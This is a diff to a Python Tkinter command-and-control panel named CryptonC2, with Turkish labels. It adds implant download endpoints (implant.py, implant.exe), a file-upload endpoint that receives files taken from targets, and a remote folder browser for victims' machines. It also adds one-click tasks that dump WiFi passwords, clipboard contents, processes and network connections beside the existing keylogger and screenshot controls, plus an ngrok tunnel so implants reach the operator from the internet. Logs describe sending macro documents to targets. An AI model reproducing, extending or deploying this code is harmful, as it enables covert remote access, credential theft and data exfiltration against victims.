@@ -100,7 +100,8 @@ APP = None   # main() icinde atanir
 
 
 class BeaconHandler(http.server.BaseHTTPRequestHandler):
-    """HTTPS 8443: implant beacon'lari."""
+    """HTTPS 8443: implant beacon'lari + dosya servisi (tek port,
+    ngrok tuzeliyle disaridan erisim icin yeterli)."""
 
     def _send_json(self, obj):
         data = json.dumps(obj).encode()
@@ -110,19 +111,78 @@ class BeaconHandler(http.server.BaseHTTPRequestHandler):
         self.end_headers()
         self.wfile.write(data)
 
-    def do_POST(self):
-        if self.path != "/beacon":
+    def _serve_file(self, path, ctype="application/octet-stream"):
+        try:
+            with open(path, "rb") as fh:
+                data = fh.read()
+        except Exception:
             self.send_error(404)
             return
-        length = int(self.headers.get("Content-Length", 0) or 0)
+        self.send_response(200)
+        self.send_header("Content-Type", ctype)
+        self.send_header("Content-Length", str(len(data)))
+        self.end_headers()
+        self.wfile.write(data)
+
+    def _serve_implant(self, exe=False):
         try:
-            data = json.loads(self.rfile.read(length).decode("utf-8",
-                                                             "replace"))
+            if exe:
+                self._serve_file(IMPLANT_EXE)
+                return
+            with open(IMPLANT_FILE, "r", encoding="utf-8") as fh:
+                src = fh.read()
+            src = src.replace("{{C2_HOST}}", APP.c2_ip.get().strip())
+            data = src.encode("utf-8")
+            self.send_response(200)
+            self.send_header("Content-Type", "text/x-python")
+            self.send_header("Content-Length", str(len(data)))
+            self.end_headers()
+            self.wfile.write(data)
         except Exception:
-            self.send_error(400)
-            return
-        tasks = APP.handle_beacon(data, self.client_address[0])
-        self._send_json({"tasks": tasks})
+            self.send_error(500)
+
+    def do_GET(self):
+        if self.path.startswith("/implant.py"):
+            self._serve_implant(exe=False)
+        elif self.path.startswith("/implant.exe"):
+            self._serve_implant(exe=True)
+        elif self.path.startswith("/file/"):
+            name = os.path.basename(self.path[6:])
+            self._serve_file(os.path.join(FILES_DIR, name))
+        else:
+            self.send_response(200)
+            self.send_header("Content-Type", "text/html; charset=utf-8")
+            self.end_headers()
+            self.wfile.write(b"CryptonC2")
+
+    def do_POST(self):
+        if self.path == "/beacon":
+            length = int(self.headers.get("Content-Length", 0) or 0)
+            try:
+                data = json.loads(self.rfile.read(length).decode(
+                    "utf-8", "replace"))
+            except Exception:
+                self.send_error(400)
+                return
+            tasks = APP.handle_beacon(data, self.client_address[0])
+            self._send_json({"tasks": tasks})
+        elif self.path.startswith("/upload"):
+            from urllib.parse import urlparse, parse_qs
+            qs = parse_qs(urlparse(self.path).query)
+            name = (qs.get("name", ["file.bin"])[0])[:128]
+            iid = qs.get("id", ["?"])[0][:16]
+            length = int(self.headers.get("Content-Length", 0) or 0)
+            data = self.rfile.read(length)
+            os.makedirs(RECEIVED_DIR, exist_ok=True)
+            safe = re.sub(r"[^A-Za-z0-9._-]", "_", name)
+            out = os.path.join(RECEIVED_DIR, f"{iid}_{safe}")
+            with open(out, "wb") as fh:
+                fh.write(data)
+            APP.log(f"📥 {iid} dosya gonderdi: {safe} ({len(data)} bayt) "
+                    f"-> {out}")
+            self._send_json({"ok": True})
+        else:
+            self.send_error(404)
 
     def log_message(self, *a):
         pass
@@ -229,6 +289,7 @@ class CryptonC2App:
         self.lock = threading.Lock()
         self.servers = []
         self.running = False
+        self.tunnel = None        # ngrok (host, port)
         self.vt_cancel = threading.Event()
 
         self.setup_ui()
@@ -315,15 +376,18 @@ class CryptonC2App:
         nb = ttk.Notebook(self.root)
         nb.pack(fill="both", expand=True, padx=14, pady=6)
         tab_impl = ttk.Frame(nb, style="Panel.TFrame")
+        tab_files = ttk.Frame(nb)
         tab_payload = ttk.Frame(nb, style="Panel.TFrame")
         tab_keylog = ttk.Frame(nb)
         tab_log = ttk.Frame(nb)
         nb.add(tab_impl, text="  İmplantlar  ")
+        nb.add(tab_files, text="  Dosyalar  ")
         nb.add(tab_payload, text="  Payload Üretici  ")
         nb.add(tab_keylog, text="  Keylogger  ")
         nb.add(tab_log, text="  Loglar  ")
 
         self.build_implant_tab(tab_impl)
+        self.build_file_tab(tab_files)
         self.build_payload_tab(tab_payload)
         self.build_keylog_tab(tab_keylog)
         self.build_log_tab(tab_log)
@@ -342,14 +406,16 @@ class CryptonC2App:
                                         style="Crypton.TButton",
                                         command=self.toggle_server)
         self.start_srv_btn.pack(side="left", padx=(0, 10))
+        ttk.Button(srv, text="🌍 ngrok Tüneli", style="Ghost.TButton",
+                   command=self.start_ngrok).pack(side="left", padx=(0, 10))
         ttk.Label(srv, text="C2 IP:", style="Panel.TLabel"
                   ).pack(side="left", padx=(0, 4))
         self.c2_ip = tk.StringVar(value=get_local_ip())
         ttk.Entry(srv, textvariable=self.c2_ip, width=16).pack(
             side="left", padx=(0, 10))
         ttk.Label(srv,
-                  text=f"beacon: https://IP:{HTTPS_PORT}  •  "
-                       f"dosya: http://IP:{HTTP_PORT}",
+                  text=f"tek port: https://IP:{HTTPS_PORT} "
+                       f"(beacon + dosya + implant.exe)",
                   style="Dim.TLabel").pack(side="left")
 
         # implant tablosu
@@ -381,6 +447,15 @@ class CryptonC2App:
         quick.pack(fill="x", padx=12, pady=(0, 6))
         for text, style, cmd in (
                 ("📸 Ekran Görüntüsü", "Blue.TButton", self.send_screenshot),
+                ("📂 Klasör Listele", "Ghost.TButton", self.ask_ls),
+                ("⚙ Süreçler", "Ghost.TButton",
+                 lambda: self.send_simple("tasklist", "")),
+                ("🌐 Ağ Bağlantıları", "Ghost.TButton",
+                 lambda: self.send_simple("netstat", "")),
+                ("🔑 WiFi Şifreleri", "Ghost.TButton",
+                 lambda: self.send_simple("wifi", "")),
+                ("📋 Pano", "Ghost.TButton",
+                 lambda: self.send_simple("clip", "")),
                 ("⌨ Keylogger ON", "Ghost.TButton",
                  lambda: self.send_simple("keylog", "on")),
                 ("⌨ Keylogger OFF", "Ghost.TButton",
@@ -410,6 +485,42 @@ class CryptonC2App:
             f, bg=self.C_PANEL2, fg=self.C_TEXT, font=("Consolas", 9),
             state="disabled", bd=0, height=8, padx=8, pady=6)
         self.out_box.pack(fill="both", expand=True, padx=12, pady=(2, 12))
+
+    def build_file_tab(self, f):
+        """Hedefteki klasorleri gezinme paneli."""
+        bar = tk.Frame(f, bg=self.C_PANEL)
+        bar.pack(fill="x", padx=12, pady=(12, 6))
+        ttk.Label(bar, text="Yol:", style="Panel.TLabel"
+                  ).pack(side="left", padx=(0, 6))
+        self.file_path_var = tk.StringVar(value="C:\\Users\\")
+        e = ttk.Entry(bar, textvariable=self.file_path_var)
+        e.pack(side="left", fill="x", expand=True, padx=(0, 8))
+        e.bind("<Return>", lambda ev: self.browse_path())
+        ttk.Button(bar, text="📂  Git", style="Crypton.TButton",
+                   command=self.browse_path).pack(side="left", padx=(0, 6))
+        ttk.Button(bar, text="⬆  Üst Klasör", style="Ghost.TButton",
+                   command=self.browse_up).pack(side="left")
+        ttk.Label(f, text="Çift tıkla → klasöre gir  •  gezinme gecikmesi "
+                          "~5 sn (beacon aralığı)", style="Dim.TLabel"
+                  ).pack(anchor="w", padx=12, pady=(0, 4))
+
+        wrap = tk.Frame(f, bg=self.C_BG)
+        wrap.pack(fill="both", expand=True, padx=12, pady=(0, 12))
+        cols = ("Ad", "Tür", "Boyut")
+        self.file_tree = ttk.Treeview(wrap, columns=cols, show="headings",
+                                      height=14)
+        for c, w, a in zip(cols, (420, 100, 140), "wwe"):
+            self.file_tree.heading(c, text=c, anchor=a)
+            self.file_tree.column(c, width=w, anchor=a)
+        vsb = ttk.Scrollbar(wrap, orient="vertical",
+                            command=self.file_tree.yview)
+        self.file_tree.configure(yscrollcommand=vsb.set)
+        self.file_tree.pack(side="left", fill="both", expand=True)
+        vsb.pack(side="right", fill="y")
+        self.file_tree.tag_configure("dir", foreground=self.C_BLUE)
+        self.file_tree.bind("<Double-1>", self.on_file_open)
+        self.cur_dir = {}        # iid -> hedefteki aktif yol
+        self.row_paths = {}      # tree item -> hedefteki tam yol
 
     def build_payload_tab(self, f):
         box = tk.Frame(f, bg=self.C_PANEL, highlightthickness=1,
@@ -516,7 +627,10 @@ class CryptonC2App:
             return
         if not self.c2_ip.get().strip():
             self.c2_ip.set(get_local_ip())
-        self.payload_url.set(f"http://{self.c2_ip.get().strip()}:{HTTP_PORT}")
+        if self.tunnel:
+            self.payload_url.set(f"{self.tunnel[0]}:{self.tunnel[1]}")
+        else:
+            self.payload_url.set(f"{self.c2_ip.get().strip()}:{HTTPS_PORT}")
         try:
             crt, key = certs
             httpd = http.server.ThreadingHTTPServer(("0.0.0.0", HTTPS_PORT),
@@ -540,12 +654,12 @@ class CryptonC2App:
             return
         self.running = True
         self.start_srv_btn.configure(text="⏹  SUNUCUYU DURDUR")
-        self.log(f"🟢 C2 aktif! beacon: https://"
-                 f"{self.c2_ip.get().strip()}:{HTTPS_PORT}/beacon — "
-                 f"implant dagitimi: http://{self.c2_ip.get().strip()}:"
-                 f"{HTTP_PORT}/implant.py")
-        self.log("ℹ Payload Üretici sekmesinden makro doküman üret, "
-                 "hedefe gönder, implant burada görünecek.")
+        base = (f"{self.tunnel[0]}:{self.tunnel[1]}" if self.tunnel
+                else f"{self.c2_ip.get().strip()}:{HTTPS_PORT}")
+        self.log(f"🟢 C2 aktif! beacon + dosya servisi: "
+                 f"https://{base} (tek port)")
+        self.log("ℹ Payload Uretici sekmesinden makro dokuman uret, "
+                 "hedefe gonder, implant burada gorunecek.")
 
     def stop_server(self):
         for srv in self.servers:
@@ -610,6 +724,11 @@ class CryptonC2App:
                                     f"{r.get('data', '')}\n\n")
                 self.out_box.see("end")
                 self.out_box.configure(state="disabled")
+            self.root.after(0, _app)
+        elif rtype == "dirlist":
+            self.log(f"📁 {iid} klasor listelendi")
+            def _app():
+                self._update_file_tree(iid, r)
             self.root.after(0, _app)
         else:
             self.log(f"ℹ {iid}: {r.get('data', '')}")
@@ -682,6 +801,121 @@ class CryptonC2App:
             self.log(f"📤 {name} dosya servis kuyruguna eklendi "
                      f"(hedef %APPDATA%\\CryptonSvc'ye indirecek)")
 
+    def ask_ls(self):
+        path = tk.simpledialog.askstring(
+            "Klasör Listele", "Hedefteki klasör yolu:",
+            initialvalue=self.file_path_var.get(), parent=self.root)
+        if path:
+            self.file_path_var.set(path)
+            if self._queue_task({"cmd": "ls", "arg": path.strip()}):
+                self.log(f"📂 klasor listeleme istegi: {path}")
+
+    def browse_path(self):
+        path = self.file_path_var.get().strip()
+        if path and self._queue_task({"cmd": "ls", "arg": path}):
+            self.log(f"📂 klasor listeleme istegi: {path}")
+
+    def browse_up(self):
+        cur = self.cur_dir.get(self._selected_implant(), "")
+        if cur:
+            parent = os.path.dirname(cur.rstrip("\\/")) or cur
+            self.file_path_var.set(parent)
+            self._queue_task({"cmd": "ls", "arg": parent})
+
+    def on_file_open(self, event):
+        iid = self._selected_implant()
+        item = self.file_tree.focus()
+        if not iid or not item:
+            return
+        p = self.row_paths.get(item)
+        if p and os.path.sep or p:
+            pass
+        if p:
+            self.file_path_var.set(p)
+            self._queue_task({"cmd": "ls", "arg": p})
+
+    def _update_file_tree(self, iid, r):
+        """Implanttan gelen 'dirlist' sonucunu Dosyalar sekmesine doker."""
+        cur = r.get("path", "")
+        self.cur_dir[iid] = cur
+        self.file_path_var.set(cur)
+        for i in self.file_tree.get_children():
+            self.file_tree.delete(i)
+        self.row_paths.clear()
+        lines = (r.get("data") or "").splitlines()
+        if lines and lines[0].startswith("Klasor:"):
+            lines = lines[1:]
+        for line in lines[:500]:
+            if "\t" not in line:
+                continue
+            parts = line.split("\t")
+            if parts[0] == "D":
+                name = parts[1]
+                size = "<KLS>"
+                full = os.path.join(cur, name)
+                self.file_tree.insert("", "end", values=(name, "Klasör", ""),
+                                      tags=("dir",))
+                self.row_paths[self.file_tree.get_children()[-1]] = full
+            elif parts[0] == "F":
+                if len(parts) >= 3:
+                    size, name = parts[1], parts[2]
+                else:
+                    size, name = "?", parts[1]
+                self.file_tree.insert("", "end", values=(name, "Dosya",
+                                                         size))
+                self.row_paths[self.file_tree.get_children()[-1]] = \
+                    os.path.join(cur, name)
+        self.log(f"📁 {iid} klasor listelendi: {cur} "
+                 f"({len(self.file_tree.get_children())} ogge)")
+
+    def start_ngrok(self):
+        """ngrok tcp tunnel baslatir ve genel adresi panele yazar."""
+        ngrok = shutil.which("ngrok")
+        if not ngrok:
+            messagebox.showinfo(
+                "ngrok yok",
+                "ngrok kurulu degil.\n\n1) https://ngrok.com/download\n"
+                "2) ngrok config add-authtoken <TOKEN>\n"
+                "3) Bu aracta tekrar 'ngrok Tuneli'ne bas\n\n"
+                "Tuzel: implant internetten Kali'ne baglanir.")
+            return
+        try:
+            subprocess.Popen(["ngrok", "tcp", str(HTTPS_PORT)],
+                             stdout=subprocess.DEVNULL,
+                             stderr=subprocess.DEVNULL)
+            self.log("🌍 ngrok baslatildi (tcp -> "
+                     f"{HTTPS_PORT}), tuzel bilgisi aliniyor...")
+        except Exception as e:
+            self.log(f"❌ ngrok baslatilamadi: {e}")
+            return
+
+        def _fetch():
+            time.sleep(4)
+            for _ in range(10):
+                try:
+                    with urllib.request.urlopen(
+                            "http://127.0.0.1:4040/api/tunnels",
+                            timeout=5) as r:
+                        data = json.loads(r.read().decode())
+                    for t in data.get("tunnels", []):
+                        if t.get("proto") == "tcp":
+                            pub = t.get("public_url", "")  # tcp://host:port
+                            addr = pub.split("://", 1)[-1]
+                            host, _, port = addr.partition(":")
+                            self.tunnel = (host, int(port or HTTPS_PORT))
+                            self.root.after(0, lambda: self.payload_url.set(
+                                f"{host}:{int(port or HTTPS_PORT)}"))
+                            self.log(f"🌍 TUNEL AKTIF: {addr} -> "
+                                     f"127.0.0.1:{HTTPS_PORT}")
+                            self.log("ℹ Payload Uretici artik bu adresi "
+                                     "kullanir — dokuman internetten "
+                                     "baglanir (NGROK host + port).")
+                            return
+                except Exception:
+                    time.sleep(2)
+            self.log("⚠ ngrok API okunamadi (4040 kapali mi?)")
+        threading.Thread(target=_fetch, daemon=True).start()
+
     def on_select_implant(self, event):
         self.out_box.configure(state="normal")
         self.out_box.delete("1.0", "end")
@@ -695,7 +929,7 @@ class CryptonC2App:
     # ---------- payload uretimi ----------
     def generate_payload(self):
         c2 = self.payload_url.get().strip() or \
-            f"http://{self.c2_ip.get().strip()}:{HTTP_PORT}"
+            f"{self.c2_ip.get().strip()}:{HTTPS_PORT}"
         kind = self.doc_kind.get()
         name = self.doc_name.get().strip() or None
         try:
